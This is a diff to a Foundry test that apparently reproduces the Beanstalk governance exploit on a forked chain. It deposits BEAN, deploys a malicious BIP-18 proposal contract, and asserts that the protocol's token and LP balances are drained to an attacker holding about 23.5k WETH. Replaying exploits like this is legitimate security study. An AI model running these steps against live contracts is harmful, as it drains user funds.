@@ -2,8 +2,7 @@
 pragma solidity ^0.8.13;
 
 import {Test, console} from "forge-std/Test.sol";
-import {VulnerableDAO} from "../src/VulnerableDAO.sol";
-import {BeanAttack, InitBip18} from "../src/BeanAttack.sol";
+import {BeanAttack, InitBip18} from "../../src/Beanstalk/BeanAttack.sol";
 // import "@openzeppelin/contracts/token/ERC20/ERC20.sol";
 import "@openzeppelin/contracts/interfaces/IERC20.sol";
 import "@openzeppelin/contracts/token/ERC20/utils/SafeERC20.sol";
@@ -236,7 +235,7 @@ contract beanHackTest is Test {
         bean.approve(address(beanStalk), type(uint256).max); // Approve Beanstalk to spend BEAN tokens
         beanStalk.depositBeans(bean.balanceOf(attacker)); // Deposit BEAN tokens into Beanstalk ( I think this is like a wrapper function specifally for bean token?)
         //also the exact depositbean number is differnet I guess due to "slippage" or reserve differenecs or whatever
-        //but Im pretty sure he just did "balanceOf" and not necessary a super exact amount
+        //but Im pretty sure he just did "balanceOf" and not necessarily an exact amount
 
         InitBip18 bip18 = new InitBip18(attacker, UkraineWallet);
         console.log("Bip18 address: %s", address(bip18));
@@ -277,7 +276,7 @@ contract beanHackTest is Test {
         //     // activeBip = 0;
         // }
 
-        uint32 targetBip = 18;
+        // uint32 targetBip = 18;
         // console.log("Target BIP to vote on: %s", targetBip);
         // console.log("Attacker Roots before vote:", beanStalk.balanceOfRoots(attacker));
         // console.log("Total Roots before vote:", beanStalk.totalRoots());
@@ -389,22 +388,22 @@ contract beanHackTest is Test {
     }
 
     function _isSolved() internal view {
-        IERC20 bean = IERC20(0xDC59ac4FeFa32293A95889Dc396682858d52e5Db); // BEAN token address
-        IERC20 dai = IERC20(0x6B175474E89094C44Da98b954EedeAC495271d0F);
-        IERC20 usdc = IERC20(0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48);
-        IERC20 usdt = IERC20(0xdAC17F958D2ee523a2206206994597C13D831ec7);
-        IERC20 threeCrv = IERC20(0x3a70DfA7d2262988064A2D051dd47521E43c9BdD);
-        IWETH weth = IWETH(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2); // WETH token address
-        IERC20 lusd = IERC20(0x5f98805A4E8be255a32880FDeC7F6728C6568bA0); // LUSD token address
-        IERC20 BEAN3CRV_f = IERC20(0x3a70DfA7d2262988064A2D051dd47521E43c9BdD);
-        IERC20 BEANLUSD_F = IERC20(0xD652c40fBb3f06d6B58Cb9aa9CFF063eE63d465D);
+        // IERC20 bean = IERC20(0xDC59ac4FeFa32293A95889Dc396682858d52e5Db); // BEAN token address
+        // IERC20 dai = IERC20(0x6B175474E89094C44Da98b954EedeAC495271d0F);
+        // IERC20 usdc = IERC20(0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48);
+        // IERC20 usdt = IERC20(0xdAC17F958D2ee523a2206206994597C13D831ec7);
+        // IERC20 threeCrv = IERC20(0x3a70DfA7d2262988064A2D051dd47521E43c9BdD);
+        // IWETH weth = IWETH(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2); // WETH token address
+        // IERC20 lusd = IERC20(0x5f98805A4E8be255a32880FDeC7F6728C6568bA0); // LUSD token address
+        // IERC20 BEAN3CRV_f = IERC20(0x3a70DfA7d2262988064A2D051dd47521E43c9BdD);
+        // IERC20 BEANLUSD_F = IERC20(0xD652c40fBb3f06d6B58Cb9aa9CFF063eE63d465D);
         IERC20 uniSwapV2ERC = IERC20(0x87898263B6C5BABe34b4ec53F22d98430b91e371);
 
         
         assertEq(bean.balanceOf(address(beanStalk)), 0, "Beanstalk BEAN balance should be drained");
         assertEq(threeCrv.balanceOf(address(beanStalk)), 0, "Beanstalk 3CRV balance should be drained");
-        assertEq(BEAN3CRV_f.balanceOf(address(beanStalk)), 0, "Beanstalk BEAN:3CRV LP balance should be drained");
-        assertEq(BEANLUSD_F.balanceOf(address(beanStalk)), 0, "Beanstalk BEAN:LUSD LP balance should be drained");
+        assertEq(IERC20(address(BEAN3CRV_f)).balanceOf(address(beanStalk)), 0, "Beanstalk BEAN:3CRV LP balance should be drained");
+        assertEq(IERC20(address(BEANLUSD_F)).balanceOf(address(beanStalk)), 0, "Beanstalk BEAN:LUSD LP balance should be drained");
         assertEq(uniSwapV2ERC.balanceOf(address(beanStalk)), 0, "Beanstalk Uniswap BEAN:WETH LP balance should be drained");
         
         assertGt(attacker.balance, 23_500*1e18, "Attacker should have at least ~23/24k WETH");
